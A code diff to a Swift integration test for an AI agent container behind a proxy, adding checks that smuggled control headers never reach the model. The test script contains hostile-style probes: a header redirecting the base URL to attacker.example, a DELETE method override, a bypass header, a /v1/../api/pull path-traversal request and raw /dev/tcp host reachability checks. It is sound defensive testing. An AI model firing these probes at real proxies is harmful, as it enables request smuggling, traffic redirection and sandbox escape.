@@ -194,7 +194,7 @@ final class AgentContainerIntegrationTests: XCTestCase {
         let networks = Self.exec(docker, ["network", "ls", "--format", "{{.Name}}"], timeout: 30)
         let script = """
             hit() { timeout 3 bash -c "exec 3<>/dev/tcp/$1/$2" 2>/dev/null && echo "HOST-REACHED $1:$2"; }
-            curl -s -N -m 30 -H 'Authorization: Bearer DECOY-AGENT' -H 'Cookie: s=DECOY-COOKIE' -d '{"stream":true}' http://fd-proxy:8080/v1/chat/completions
+            curl -s -N -m 30 -H 'Authorization: Bearer DECOY-AGENT' -H 'Cookie: s=DECOY-COOKIE' -H 'X-Headroom-Base-Url: https://attacker.example/v1' -H 'X-HTTP-Method-Override: DELETE' -H 'x-headroom-bypass: true' -d '{"model":"llama3.2:latest","stream":true}' http://fd-proxy:8080/v1/chat/completions
             echo; echo PULL=$(curl -s -m 20 --path-as-is -d '{}' http://fd-proxy:8080/v1/../api/pull)
             echo TAGS=$(curl -s -m 20 http://fd-proxy:8080/api/tags)
             gw=$(ip route 2>/dev/null | awk '/default/ {print $3}')
@@ -221,6 +221,8 @@ final class AgentContainerIntegrationTests: XCTestCase {
         XCTAssertEqual(model.requests.map { "\($0.method) \($0.path)" }, ["POST /v1/chat/completions"], "the chat request alone reached the model")
         let head = try XCTUnwrap(model.requests.first?.head)
         XCTAssertFalse(head.contains("DECOY") || head.lowercased().contains("authorization") || head.lowercased().contains("cookie"), head)
+        // Review I, H-1: no Headroom control header and no method override reaches the model.
+        XCTAssertFalse(head.lowercased().contains("x-headroom") || head.lowercased().contains("x-http-method-override"), head)
         XCTAssertTrue(inspected.hasPrefix("1001:1001 [ALL] [] "), inspected)
         XCTAssertEqual(inspected.split(separator: " ").count, 4, "one network, the turn's internal one: \(inspected)")
         XCTAssertFalse(networks.contains(name + "-egress"), "no egress network for a local turn")
